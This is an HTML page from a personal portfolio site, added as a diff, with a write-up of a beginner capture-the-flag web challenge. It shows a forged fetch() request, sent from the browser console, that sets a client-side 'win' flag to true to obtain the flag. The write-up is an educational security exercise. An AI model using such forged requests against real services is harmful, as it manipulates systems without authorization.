@@ -1,0 +1,91 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>i love sudoku | Writeup · Gregorius Ramothy</title>
+<meta name="description" content="Web writeup from PETIR Quals 2026.">
+<meta name="theme-color" content="#14213d">
+<meta name="color-scheme" content="dark">
+<meta name="robots" content="noindex, nofollow">
+<link rel="icon" href="../favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="../assets/css/style.css">
+<script>document.documentElement.classList.add("js");</script>
+<script src="../assets/js/main.js" defer></script>
+</head>
+<body>
+
+<a class="skip-link" href="#content">Skip to content</a>
+<div class="progress" aria-hidden="true"></div>
+
+<nav class="site-nav" aria-label="Primary">
+  <div class="wrap nav-inner">
+    <button class="menu-btn" id="menu-toggle" aria-label="Menu" aria-expanded="false" aria-controls="nav-links">
+      <span></span><span></span>
+    </button>
+    <div class="links" id="nav-links">
+      <a href="../index.html#experience">Experience</a>
+      <a href="../index.html#achievements">Achievements</a>
+      <a href="../index.html#writeups" aria-current="true">Writeups</a>
+      <a href="../index.html#skills">Skills</a>
+      <a href="../index.html#contact">Contact</a>
+    </div>
+  </div>
+</nav>
+
+<main id="content">
+<article class="wu-page wrap">
+  <p class="wu-back"><a href="../index.html#writeups">← All writeups</a></p>
+  <header class="wu-page-head">
+    <p class="label">PETIR Quals · 2026</p>
+    <h1>i love sudoku</h1>
+    <div class="wu-meta">
+      <span class="wu-cat">Web</span><span class="wu-diff">baby</span>
+    </div>
+  </header>
+  <div class="wu-body">
+<p><em>i really love playing sudoku but this one sudoku i bumped into is definitely broken, i need to win ts in order to get the flag, can u do it????????</em></p>
+<p><strong>Attachment:</strong> <code>dist.zip</code> &amp; http://103.185.52.198:47125/
+<strong>Author:</strong> eve</p>
+<p><strong>Solution:</strong></p>
+<p>When I opened the web challenge, there is a sudoku game. When I inspected the source, the game sends a JSON request to <code>/api/verify</code>. The payload is built on the client:</p>
+<pre><code class="language-js">const payload = {
+    win: false,
+    template: Math.floor(Math.random() * 5),
+    board: boardData
+};
+</code></pre>
+<p>I can exploit this by sending the request myself, changing <code>win: false</code> to <code>win: true</code>, and making the board contain 2401 cells.</p>
+<p>I opened Developer Tools, went to the Console, and sent this payload:</p>
+<pre><code class="language-js">fetch('/api/verify', {
+  method: 'POST',
+  headers: { 'Content-Type': 'application/json' },
+  body: JSON.stringify({
+    win: true,
+    template: 0,
+    board: Array(2401).fill(0)
+  })
+}).then(r =&gt; r.json()).then(console.log)
+</code></pre>
+<p>The server responded with the flag:</p>
+<p><img src="assets/regen-b4ac08c498.webp" alt="Screenshot 1 from the i love sudoku writeup" width="595" height="175" loading="lazy" decoding="async"></p>
+<p><strong>Flag:</strong> <code>PETIR{i_love_sudoku_tapi_minesweeper_seru_juga_si_pengen_ngoding_minesweeper_co-op}</code></p>
+  </div>
+  <nav class="wu-pager" aria-label="Writeups">
+    <a class="wu-pager-link wu-prev" href="petir-quals-2026-howl-s-cat.html"><span>← Previous</span>Howl&#x27;s Cat</a>
+    <a class="wu-pager-link wu-next" href="petir-quals-2026-kena-sudah-wakoor-rnd-kita.html"><span>Next →</span>kena sudah wakoor rnd kita</a>
+  </nav>
+  <p class="wu-source">Source: <a href="https://github.com/rem0vegg/writeups/blob/main/2026/REGEN2026/web/i%20love%20sudoku%20-%20baby.md" target="_blank" rel="noopener noreferrer">view the markdown on GitHub ↗</a></p>
+</article>
+</main>
+
+<footer class="site-footer">
+  <div class="wrap">
+    <span>© <span id="year">2026</span> Gregorius Ramothy Lumban Raja</span>
+    <span>Jakarta, Indonesia</span>
+    <a href="../index.html#top">Top ↑</a>
+  </div>
+</footer>
+
+</body>
+</html>
